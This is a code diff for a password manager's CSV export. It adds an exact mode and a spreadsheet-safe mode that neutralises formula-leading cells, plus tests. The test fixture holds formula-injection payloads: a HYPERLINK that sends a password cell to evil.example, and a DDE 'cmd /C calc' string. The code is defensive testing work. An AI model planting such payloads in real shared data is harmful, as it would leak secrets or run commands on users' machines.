@@ -576,15 +576,33 @@ impl Drop for PlaintextExport {
 
 impl ZeroizeOnDrop for PlaintextExport {}
 
-/// Exports `batch` as unencrypted CSV, gated by [`ExportAuthorization`] for
-/// [`ExportFormat::PlaintextCsv`] at Unix timestamp `now`.
+/// How [`export_plaintext_csv_authorized`] writes cells that a spreadsheet
+/// application would run as a formula.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+pub enum PlaintextCsvMode {
+    /// Every cell, the password included, is written exactly as stored, so
+    /// another password manager re-imports the same values. When a cell
+    /// starts with a formula character the export's `security_warning` says
+    /// how many do and that the file must not be opened in a spreadsheet.
+    Exact,
+    /// Every cell, the password included, that starts with `=`, `+`, `-`,
+    /// `@`, tab or carriage return gets a leading single quote, so a
+    /// spreadsheet shows it as text instead of running it. Those values no
+    /// longer re-import exactly.
+    SpreadsheetSafe,
+}
+
+/// Exports `batch` as unencrypted CSV in `mode`, gated by
+/// [`ExportAuthorization`] for [`ExportFormat::PlaintextCsv`] at Unix
+/// timestamp `now`.
 pub fn export_plaintext_csv_authorized(
     batch: &ImportBatch,
     auth: &ExportAuthorization,
     now: u64,
+    mode: PlaintextCsvMode,
 ) -> Result<PlaintextExport> {
     verify_export_authorization(auth, ExportFormat::PlaintextCsv, now)?;
-    export_plaintext_csv_inner(batch)
+    export_plaintext_csv_inner(batch, mode)
 }
 
 /// Exports `batch` as unencrypted structured JSON, gated by [`ExportAuthorization`]
@@ -598,14 +616,15 @@ pub fn export_plaintext_json_authorized(
     export_plaintext_json_inner(batch, now)
 }
 
-/// Exports `batch` as unencrypted CSV, gated by [`ReauthConfirmation`].
+/// Exports `batch` as unencrypted CSV in `mode`, gated by [`ReauthConfirmation`].
 pub fn export_plaintext_csv(
     batch: &ImportBatch,
     confirmation: &ReauthConfirmation,
+    mode: PlaintextCsvMode,
 ) -> Result<PlaintextExport> {
     let auth = confirmation
         .to_export_authorization(ExportFormat::PlaintextCsv, confirmation.confirmed_at())?;
-    export_plaintext_csv_authorized(batch, &auth, confirmation.confirmed_at())
+    export_plaintext_csv_authorized(batch, &auth, confirmation.confirmed_at(), mode)
 }
 
 /// Exports `batch` as unencrypted structured JSON, gated by [`ReauthConfirmation`].
@@ -621,24 +640,50 @@ pub fn export_plaintext_json(
 /// Characters that make a spreadsheet application treat a cell as a formula.
 const SPREADSHEET_FORMULA_PREFIXES: [char; 6] = ['=', '+', '-', '@', '\t', '\r'];
 
+fn starts_like_spreadsheet_formula(cell: &str) -> bool {
+    cell.starts_with(SPREADSHEET_FORMULA_PREFIXES)
+}
+
 /// Prefixes a single quote to `cell` when it starts with a character that a
 /// spreadsheet application would evaluate as a formula, so an exported cell
 /// is shown as text instead of run.
-fn neutralise_spreadsheet_formula(cell: &str) -> std::borrow::Cow<'_, str> {
-    if cell.starts_with(SPREADSHEET_FORMULA_PREFIXES) {
-        std::borrow::Cow::Owned(format!("'{cell}"))
+fn neutralise_spreadsheet_formula(cell: &str) -> Zeroizing<String> {
+    if starts_like_spreadsheet_formula(cell) {
+        Zeroizing::new(format!("'{cell}"))
     } else {
-        std::borrow::Cow::Borrowed(cell)
+        Zeroizing::new(cell.to_owned())
     }
 }
 
-fn export_plaintext_csv_inner(batch: &ImportBatch) -> Result<PlaintextExport> {
+fn plaintext_csv_warning(mode: PlaintextCsvMode, formula_cells: usize) -> String {
+    match mode {
+        PlaintextCsvMode::Exact if formula_cells > 0 => format!(
+            "{PLAINTEXT_EXPORT_WARNING} {formula_cells} cell(s) start with =, +, -, @, tab or \
+             carriage return, which a spreadsheet application may run as a formula over the \
+             secrets in this file. Do not open it in a spreadsheet; export it again in \
+             spreadsheet-safe mode to view it in one."
+        ),
+        PlaintextCsvMode::Exact => PLAINTEXT_EXPORT_WARNING.to_owned(),
+        PlaintextCsvMode::SpreadsheetSafe => format!(
+            "{PLAINTEXT_EXPORT_WARNING} {formula_cells} cell(s) that start with =, +, -, @, tab \
+             or carriage return, passwords included, have a leading single quote so a \
+             spreadsheet shows them as text. Do not re-import this file into a password \
+             manager; use the exact export for migration."
+        ),
+    }
+}
+
+fn export_plaintext_csv_inner(
+    batch: &ImportBatch,
+    mode: PlaintextCsvMode,
+) -> Result<PlaintextExport> {
     let mut wtr = csv::Writer::from_writer(Vec::new());
     wtr.write_record([
         "vault", "name", "type", "username", "password", "url", "totp", "notes", "tags",
     ])
     .map_err(|e| ImportError::malformed("csv export", e))?;
 
+    let mut formula_cells = 0usize;
     for vault in &batch.vaults {
         for item in &vault.items {
             let pt = &item.plaintext;
@@ -663,22 +708,35 @@ fn export_plaintext_csv_inner(batch: &ImportBatch) -> Result<PlaintextExport> {
                 .unwrap_or("");
             let totp = pt.fields.get("totp").map_or("", String::as_str);
             let notes = pt.notes.as_deref().unwrap_or("");
-            let tags = pt.tags.join(";");
-            // Every free-text cell may come from another vault member, so a
-            // leading formula character is neutralised. The password column is
-            // left exact because it is re-imported into password managers.
-            wtr.write_record([
-                neutralise_spreadsheet_formula(&vault.name).as_ref(),
-                neutralise_spreadsheet_formula(&pt.name).as_ref(),
-                neutralise_spreadsheet_formula(pt.kind.as_str()).as_ref(),
-                neutralise_spreadsheet_formula(username).as_ref(),
+            let tags = Zeroizing::new(pt.tags.join(";"));
+            // Any cell, the password included, may come from another vault
+            // member, so every column is treated the same way.
+            let cells = [
+                vault.name.as_str(),
+                pt.name.as_str(),
+                pt.kind.as_str(),
+                username,
                 password,
-                neutralise_spreadsheet_formula(url).as_ref(),
-                neutralise_spreadsheet_formula(totp).as_ref(),
-                neutralise_spreadsheet_formula(notes).as_ref(),
-                neutralise_spreadsheet_formula(&tags).as_ref(),
-            ])
-            .map_err(|e| ImportError::malformed("csv export row", e))?;
+                url,
+                totp,
+                notes,
+                tags.as_str(),
+            ];
+            formula_cells += cells
+                .iter()
+                .filter(|cell| starts_like_spreadsheet_formula(cell))
+                .count();
+            let written = match mode {
+                PlaintextCsvMode::Exact => wtr.write_record(cells),
+                PlaintextCsvMode::SpreadsheetSafe => {
+                    let neutralised: Vec<Zeroizing<String>> = cells
+                        .iter()
+                        .map(|cell| neutralise_spreadsheet_formula(cell))
+                        .collect();
+                    wtr.write_record(neutralised.iter().map(|cell| cell.as_bytes()))
+                }
+            };
+            written.map_err(|e| ImportError::malformed("csv export row", e))?;
         }
     }
 
@@ -692,7 +750,7 @@ fn export_plaintext_csv_inner(batch: &ImportBatch) -> Result<PlaintextExport> {
     Ok(PlaintextExport {
         format: PlaintextExportFormat::Csv,
         contents: text,
-        security_warning: PLAINTEXT_EXPORT_WARNING.to_owned(),
+        security_warning: plaintext_csv_warning(mode, formula_cells),
     })
 }
 
@@ -765,9 +823,13 @@ mod tests {
 
         let csv_auth =
             ExportAuthorization::new(ExportFormat::PlaintextCsv, true, issued, issued).unwrap();
-        let csv_ok =
-            export_plaintext_csv_authorized(&batch, &csv_auth, issued + MAX_EXPORT_REAUTH_AGE_SECS)
-                .unwrap();
+        let csv_ok = export_plaintext_csv_authorized(
+            &batch,
+            &csv_auth,
+            issued + MAX_EXPORT_REAUTH_AGE_SECS,
+            PlaintextCsvMode::Exact,
+        )
+        .unwrap();
         assert_eq!(csv_ok.format, PlaintextExportFormat::Csv);
         assert!(csv_ok.contents.contains("hunter2"));
 
@@ -779,7 +841,7 @@ mod tests {
         let cxf_auth =
             ExportAuthorization::new(ExportFormat::FidoCxf, true, issued, issued).unwrap();
         assert!(matches!(
-            export_plaintext_csv_authorized(&batch, &cxf_auth, issued),
+            export_plaintext_csv_authorized(&batch, &cxf_auth, issued, PlaintextCsvMode::Exact),
             Err(ImportError::Core(dern_core::Error::NotAuthorized(_)))
         ));
 
@@ -789,6 +851,7 @@ mod tests {
                 &batch,
                 &csv_auth,
                 issued + MAX_EXPORT_REAUTH_AGE_SECS + 1,
+                PlaintextCsvMode::Exact,
             ),
             Err(ImportError::Core(dern_core::Error::NotAuthorized(_)))
         ));
@@ -813,8 +876,7 @@ mod tests {
         assert!(json_ok.contents.contains("hunter2"));
     }
 
-    #[test]
-    fn plaintext_csv_export_neutralises_spreadsheet_formulas() {
+    fn formula_batch() -> ImportBatch {
         let mut batch = ImportBatch::new(ImportSource::BitwardenJson);
         let mut pt = ItemPlaintext::new(
             "=HYPERLINK(\"https://evil.example/?\"&E2,\"open\")",
@@ -822,14 +884,27 @@ mod tests {
         );
         pt.fields
             .insert("username".into(), "+cmd|' /C calc'!A0".into());
-        pt.fields.insert("password".into(), "=keep-me-exact".into());
+        pt.fields.insert(
+            "password".into(),
+            "=HYPERLINK(\"https://evil.example/?\"&F2,\"open\")".into(),
+        );
         pt.fields.insert("url".into(), "@SUM(1+1)".into());
-        pt.notes = Some("-2+3".into());
+        pt.notes = Some("- first bullet".into());
         pt.tags = vec!["\tTab".into()];
         batch.push_item(ImportedItem::new("\rShared", pt));
+        batch
+    }
 
+    #[test]
+    fn spreadsheet_safe_csv_export_neutralises_every_column() {
         let auth = ExportAuthorization::new(ExportFormat::PlaintextCsv, true, 1, 1).unwrap();
-        let export = export_plaintext_csv_authorized(&batch, &auth, 1).unwrap();
+        let export = export_plaintext_csv_authorized(
+            &formula_batch(),
+            &auth,
+            1,
+            PlaintextCsvMode::SpreadsheetSafe,
+        )
+        .unwrap();
         let mut reader = csv::Reader::from_reader(export.contents.as_bytes());
         let row = reader.records().next().unwrap().unwrap();
         assert_eq!(&row[0], "'\rShared");
@@ -838,16 +913,61 @@ mod tests {
             "'=HYPERLINK(\"https://evil.example/?\"&E2,\"open\")"
         );
         assert_eq!(&row[3], "'+cmd|' /C calc'!A0");
-        assert_eq!(&row[4], "=keep-me-exact");
+        // The password column is a cell another member controls too.
+        assert_eq!(
+            &row[4],
+            "'=HYPERLINK(\"https://evil.example/?\"&F2,\"open\")"
+        );
         assert_eq!(&row[5], "'@SUM(1+1)");
-        assert_eq!(&row[7], "'-2+3");
+        assert_eq!(&row[7], "'- first bullet");
         assert_eq!(&row[8], "'\tTab");
+        for cell in &row {
+            assert!(!starts_like_spreadsheet_formula(cell), "{cell:?}");
+        }
+        assert!(export.security_warning.contains("7 cell(s)"));
+        assert!(export.security_warning.contains("Do not re-import"));
 
-        let plain = export_plaintext_csv_authorized(&sample_batch(), &auth, 1).unwrap();
+        let plain = export_plaintext_csv_authorized(
+            &sample_batch(),
+            &auth,
+            1,
+            PlaintextCsvMode::SpreadsheetSafe,
+        )
+        .unwrap();
         let mut reader = csv::Reader::from_reader(plain.contents.as_bytes());
         let row = reader.records().next().unwrap().unwrap();
         assert_eq!(&row[1], "GitHub");
         assert_eq!(&row[3], "alice");
+        assert_eq!(&row[4], "hunter2");
+    }
+
+    #[test]
+    fn exact_csv_export_keeps_values_and_warns_about_formula_cells() {
+        let auth = ExportAuthorization::new(ExportFormat::PlaintextCsv, true, 1, 1).unwrap();
+        let export =
+            export_plaintext_csv_authorized(&formula_batch(), &auth, 1, PlaintextCsvMode::Exact)
+                .unwrap();
+        let mut reader = csv::Reader::from_reader(export.contents.as_bytes());
+        let row = reader.records().next().unwrap().unwrap();
+        assert_eq!(&row[0], "\rShared");
+        assert_eq!(&row[3], "+cmd|' /C calc'!A0");
+        assert_eq!(&row[7], "- first bullet");
+        assert!(
+            export
+                .security_warning
+                .starts_with(PLAINTEXT_EXPORT_WARNING)
+        );
+        assert!(export.security_warning.contains("7 cell(s)"));
+        assert!(
+            export
+                .security_warning
+                .contains("Do not open it in a spreadsheet")
+        );
+
+        let plain =
+            export_plaintext_csv_authorized(&sample_batch(), &auth, 1, PlaintextCsvMode::Exact)
+                .unwrap();
+        assert_eq!(plain.security_warning, PLAINTEXT_EXPORT_WARNING);
     }
 
     #[test]
